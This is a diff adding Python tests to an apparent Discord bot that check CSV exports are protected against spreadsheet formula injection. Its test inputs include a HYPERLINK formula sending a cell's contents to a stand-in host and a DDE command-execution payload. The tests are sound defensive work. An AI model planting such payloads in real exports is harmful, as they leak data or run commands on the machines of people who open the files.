@@ -88,3 +88,30 @@ def test_import_ban_salta_owner_e_sopra_il_bot():
     guild, r = _carica_ban({1: _membro(1, 1), 50: _membro(50, 40), 51: _membro(51, 30)}, tetto_pos=None)
     assert [c.args[0].id for c in guild.ban.call_args_list] == [999]
     assert r.saltati == 3
+
+
+# ---------------------------------------------------------------- SC1-3: formule nei CSV
+def test_csv_backup_neutralizza_formule():
+    import csv
+    import io
+    from core.backup_struttura_logic import esporta
+    pericolosa = '=HYPERLINK("https://truffa.example/?"&A1;"premi")'
+    for cosa, riga in (
+        ("reazioni", {"emoji": "x", "user_id": 1, "nome": pericolosa}),
+        ("ban", {"user_id": 2, "nome": "+cmd|' /C calc'!A0", "motivo": "@SUM(1)"}),
+        ("ruoli", {"nome": "-2+3", "colore": 0, "permessi": 0}),
+        ("canali", {"nome": "\t=1+1", "topic": "=1+1"}),
+    ):
+        dati, est = esporta(cosa, "csv", [riga])
+        assert est == "csv"
+        for r in list(csv.reader(io.StringIO(dati.decode())))[1:]:
+            for c in r:
+                assert c[:1] not in ("=", "+", "-", "@", "\t", "\r") or c.lstrip("-").isdigit(), f"{cosa}: {c!r}"
+
+
+def test_csv_verifica_tentativi_neutralizza_formule():
+    from core.inviti_export_logic import neutralizza_cella
+    import inspect
+    from cogs.security import verify
+    assert "neutralizza_cella" in inspect.getsource(verify), "il CSV dei tentativi non usa neutralizza_cella"
+    assert neutralizza_cella("\t=1") == "'\t=1"
